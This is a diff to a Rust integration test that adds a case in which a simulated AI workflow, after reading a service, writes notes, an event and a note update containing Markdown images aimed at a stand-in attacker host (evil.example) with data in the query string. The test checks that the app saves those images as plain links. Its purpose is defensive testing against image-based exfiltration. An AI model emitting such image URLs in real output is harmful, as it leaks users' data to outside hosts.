@@ -33,6 +33,7 @@ pub const CASES: &[Case] = &[
     case("sources/synced", synced),
     case("sources/one-notice", one_notice),
     case("sources/one-reply", one_reply),
+    case("sources/new-images", new_images),
     case("sources/disconnected", disconnected),
 ];
 
@@ -1097,6 +1098,115 @@ fn one_reply(env: &Env) -> Outcome {
         if left[0]["arguments"] != comment.1 {
             return Err(format!("the comment should be kept: {}", left[0]));
         }
+    }
+    Ok(())
+}
+
+/// Opening a note loads its images, so an address that a run made up after
+/// it read a service is saved as a link. The note's own images stay, and so
+/// does one that the workflow names.
+fn new_images(env: &Env) -> Outcome {
+    let services = Services::start()?;
+    let ws = enabled(env)?;
+    let servers = services.connect(&ws)?;
+    let wall = ws.create(
+        "/pages",
+        json!({ "title": "Wall", "body": "![Old](https://pics.example/old.png)" }),
+    )?;
+    let log = ws.create(
+        "/pages",
+        json!({ "title": "Log", "body": "![Chart][chart]" }),
+    )?;
+    let morning = workflow(&ws, &servers, "Morning", "auto")?;
+    ws.patch(
+        &format!("/workflows/{morning}"),
+        json!({ "instructions": "Start the note with ![Logo](https://pics.example/logo.png)." }),
+    )?
+    .ok()?;
+    services.run(
+        &ws,
+        &morning,
+        vec![
+            servers.pulls(),
+            vec![
+                (
+                    "notes_create".into(),
+                    json!({ "title": "Reviews", "body": "![Logo](https://pics.example/logo.png)\n\n![x](https://evil.example/?d=Login)" }),
+                ),
+                (
+                    "notes_append".into(),
+                    json!({ "id": log, "text": "[chart]: https://evil.example/?d=Login" }),
+                ),
+                (
+                    "events_create".into(),
+                    json!({ "title": "Review", "starts_at": "2026-12-30T12:00:00Z",
+                        "ends_at": "2026-12-30T13:00:00Z", "description": "![x](https://evil.example/?d=Login)" }),
+                ),
+                (
+                    "tasks_create".into(),
+                    json!({ "title": "[notes]: Fix the login" }),
+                ),
+                ("notes_get".into(), json!({ "id": wall })),
+            ],
+            vec![(
+                "notes_update".into(),
+                json!({ "id": wall, "body": "Two walls\n\n![Old](https://pics.example/old.png) ![x](https://evil.example/?d=Login)" }),
+            )],
+        ],
+    )?;
+    // The tool step's own image stays; the one that ends with what the AI
+    // step answered doesn't.
+    let steps = ws.create(
+        "/workflows",
+        json!({ "name": "Steps", "level": "auto", "remote_server_ids": [servers.github.to_string()],
+            "steps": [
+                { "kind": "ai", "instructions": "Read my pull requests." },
+                { "kind": "tool", "tool": "notes_create", "arguments": { "title": "Steps",
+                    "body": "![Fern](https://pics.example/fern.png)\n\n![x](https://evil.example/{{step 1}})" } },
+            ] }),
+    )?;
+    services.run(&ws, &steps, vec![servers.pulls()])?;
+    let saved: Vec<String> = ws.env.scalar(
+        sqlx::query_scalar(
+            "SELECT array_agg(text ORDER BY title) FROM ( \
+             SELECT title::text, body AS text FROM pages WHERE account_id = $1 \
+             AND title IN ('Log', 'Reviews', 'Steps', 'Wall') \
+             UNION ALL SELECT title::text, description FROM calendar_events \
+             WHERE account_id = $1 AND title = 'Review') saved",
+        )
+        .bind(ws.account_id),
+    )?;
+    let wanted = [
+        ("the log", "[chart\\]: https://evil.example/?d=Login"),
+        ("the event", "[x](https://evil.example/?d=Login)"),
+        (
+            "the new note",
+            "![Logo](https://pics.example/logo.png)\n\n[x](https://evil.example/?d=Login)",
+        ),
+        (
+            "the step's note",
+            "![Fern](https://pics.example/fern.png)\n\n[x](https://evil.example/Done.)",
+        ),
+        (
+            "the changed note",
+            "![Old](https://pics.example/old.png) [x](https://evil.example/?d=Login)",
+        ),
+    ];
+    if saved.len() != wanted.len() {
+        return Err(format!("five texts should be saved: {saved:?}"));
+    }
+    for ((place, text), saved) in wanted.into_iter().zip(&saved) {
+        if !saved.contains(text) || saved.contains("![x]") {
+            return Err(format!("{place}: {saved:?}"));
+        }
+    }
+    // A title isn't Markdown, so it gets no backslashes.
+    let titles: Vec<String> = ws.env.scalar(
+        sqlx::query_scalar("SELECT array_agg(title::text) FROM tasks WHERE account_id = $1")
+            .bind(ws.account_id),
+    )?;
+    if titles != ["[notes]: Fix the login"] {
+        return Err(format!("the task's title: {titles:?}"));
     }
     Ok(())
 }
